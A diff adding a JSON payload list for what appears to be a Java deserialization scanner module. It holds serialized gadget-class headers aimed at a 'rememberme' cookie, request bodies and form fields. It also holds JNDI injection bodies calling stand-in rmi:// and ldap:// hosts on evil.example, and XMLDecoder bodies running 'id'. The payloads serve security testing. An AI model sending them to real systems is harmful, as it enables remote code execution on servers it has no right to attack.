@@ -1,0 +1,144 @@
+[
+ {
+  "id": "java_deserialization-001",
+  "module": "java_deserialization",
+  "kind": "cookie",
+  "name": "rememberme",
+  "value": "rO0ABXNyADJvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVyh+j/a3t8zjgCAANbAAVpQXJnc3QAE1tMamF2YS9sYW5nL09iamVjdDs="
+ },
+ {
+  "id": "java_deserialization-002",
+  "module": "java_deserialization",
+  "kind": "cookie",
+  "name": "rememberme",
+  "value": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAO29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5jb21wYXJhdG9ycy5UcmFuc2Zvcm1pbmdDb21wYXJhdG9y"
+ },
+ {
+  "id": "java_deserialization-003",
+  "module": "java_deserialization",
+  "kind": "cookie",
+  "name": "rememberme",
+  "value": "rO0ABXNyADpjb20uc3VuLm9yZy5hcGFjaGUueGFsYW4uaW50ZXJuYWwueHNsdGMudHJheC5UZW1wbGF0ZXNJbXBsCVdPwW6sqzMDAAY="
+ },
+ {
+  "id": "java_deserialization-004",
+  "module": "java_deserialization",
+  "kind": "cookie",
+  "name": "rememberme",
+  "value": "rO0ABXNyACtvcmcuYXBhY2hlLmNvbW1vbnMuYmVhbnV0aWxzLkJlYW5Db21wYXJhdG9yz44Bgv5O8ecCAAI="
+ },
+ {
+  "id": "java_deserialization-005",
+  "module": "java_deserialization",
+  "kind": "cookie",
+  "name": "rememberme",
+  "value": "rO0ABXNyADJzdW4ucmVmbGVjdC5hbm5vdGF0aW9uLkFubm90YXRpb25JbnZvY2F0aW9uSGFuZGxlcteVjgA="
+ },
+ {
+  "id": "java_deserialization-006",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/x-java-serialized-object",
+  "value_b64": "rO0ABXNyADJvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVyh+j/a3t8zjgCAANbAAVpQXJnc3QAE1tMamF2YS9sYW5nL09iamVjdDs="
+ },
+ {
+  "id": "java_deserialization-007",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/x-java-serialized-object",
+  "value_b64": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAO29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5jb21wYXJhdG9ycy5UcmFuc2Zvcm1pbmdDb21wYXJhdG9y"
+ },
+ {
+  "id": "java_deserialization-008",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/x-java-serialized-object",
+  "value_b64": "rO0ABXNyADpjb20uc3VuLm9yZy5hcGFjaGUueGFsYW4uaW50ZXJuYWwueHNsdGMudHJheC5UZW1wbGF0ZXNJbXBsCVdPwW6sqzMDAAY="
+ },
+ {
+  "id": "java_deserialization-009",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/x-java-serialized-object",
+  "value_b64": "rO0ABXNyACtvcmcuYXBhY2hlLmNvbW1vbnMuYmVhbnV0aWxzLkJlYW5Db21wYXJhdG9yz44Bgv5O8ecCAAI="
+ },
+ {
+  "id": "java_deserialization-010",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/x-java-serialized-object",
+  "value_b64": "rO0ABXNyADJzdW4ucmVmbGVjdC5hbm5vdGF0aW9uLkFubm90YXRpb25JbnZvY2F0aW9uSGFuZGxlcteVjgA="
+ },
+ {
+  "id": "java_deserialization-011",
+  "module": "java_deserialization",
+  "kind": "form",
+  "name": "data",
+  "value": "aced0005737200326f72672e6170616368652e636f6d6d6f6e732e636f6c6c656374696f6e732e66756e63746f72732e496e766f6b65725472616e73666f726d657287e8ff6b7b7cce380200035b000569417267737400135b4c6a6176612f6c616e672f4f626a6563743b"
+ },
+ {
+  "id": "java_deserialization-012",
+  "module": "java_deserialization",
+  "kind": "form",
+  "name": "data",
+  "value": "aced00057372003a636f6d2e73756e2e6f72672e6170616368652e78616c616e2e696e7465726e616c2e78736c74632e747261782e54656d706c61746573496d706c09574fc16eacab33030006"
+ },
+ {
+  "id": "java_deserialization-013",
+  "module": "java_deserialization",
+  "kind": "arg",
+  "name": "obj",
+  "encoded": true,
+  "value": "rO0ABXNyADJvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuSW52b2tlclRyYW5zZm9ybWVyh%2Bj%2Fa3t8zjgCAANbAAVpQXJnc3QAE1tMamF2YS9sYW5nL09iamVjdDs%3D"
+ },
+ {
+  "id": "java_deserialization-014",
+  "module": "java_deserialization",
+  "kind": "arg",
+  "name": "obj",
+  "encoded": true,
+  "value": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0ABZMamF2YS91dGlsL0NvbXBhcmF0b3I7eHAAAAACc3IAO29yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5jb21wYXJhdG9ycy5UcmFuc2Zvcm1pbmdDb21wYXJhdG9y"
+ },
+ {
+  "id": "java_deserialization-015",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/json",
+  "value": "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"rmi://evil.example/Exploit\",\"autoCommit\":true}"
+ },
+ {
+  "id": "java_deserialization-016",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/json",
+  "value": "{\"a\":{\"@type\":\"java.lang.Class\",\"val\":\"com.sun.rowset.JdbcRowSetImpl\"},\"b\":{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://evil.example/a\",\"autoCommit\":true}}"
+ },
+ {
+  "id": "java_deserialization-017",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/json",
+  "value": "{\"@type\":\"org.apache.ibatis.datasource.jndi.JndiDataSourceFactory\",\"properties\":{\"data_source\":\"ldap://evil.example/a\"}}"
+ },
+ {
+  "id": "java_deserialization-018",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/json",
+  "value": "{\"@type\":\"com.mchange.v2.c3p0.WrapperConnectionPoolDataSource\",\"userOverridesAsString\":\"HexAsciiSerializedMap:aced\"}"
+ },
+ {
+  "id": "java_deserialization-019",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/xml",
+  "value": "<java version=\"1.8.0\" class=\"java.beans.XMLDecoder\"><object class=\"java.lang.ProcessBuilder\"><array class=\"java.lang.String\" length=\"1\"><void index=\"0\"><string>id</string></void></array><void method=\"start\"/></object></java>"
+ },
+ {
+  "id": "java_deserialization-020",
+  "module": "java_deserialization",
+  "kind": "body",
+  "content_type": "application/xml",
+  "value": "<java><object class=\"java.lang.Runtime\" method=\"getRuntime\"><void method=\"exec\"><string>id</string></void></object></java>"
+ }
+]
